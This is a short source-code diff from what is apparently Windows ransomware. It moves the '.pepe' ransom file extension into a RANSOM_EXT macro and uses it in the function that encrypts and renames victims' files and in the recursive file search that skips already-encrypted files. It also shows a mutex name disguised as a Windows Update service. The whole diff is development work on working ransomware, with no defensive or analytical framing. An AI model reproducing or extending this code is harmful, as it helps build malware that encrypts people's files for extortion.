@@ -116,6 +116,9 @@ static HCRYPTPROV hProv = 0;
 
 #define VERSION_MUTEX "WUService_7b21c9"
 
+#define RANSOM_EXT L".pepe"
+#define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
+
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
 
@@ -163,7 +166,7 @@ void _encrypt_file(WCHAR* filePath) {
 
     if (WCHAR* newName = (WCHAR*)_halloc((lstrlenW(filePath) + 7) * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
-        lstrcatW(newName, L".pepe");
+        lstrcatW(newName, RANSOM_EXT);
 
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
@@ -370,7 +373,7 @@ void find_files_recursive(LPCWSTR dirPath)
                                 ||
                                 lstrcmpiW(fd.cFileName + i, L".dll") == 0
                                 ||
-                                lstrcmpiW(fd.cFileName + i, L".pepe") == 0
+                                lstrcmpiW(fd.cFileName + i, RANSOM_EXT) == 0
                                 ) {
                                 goto skip;
                             }
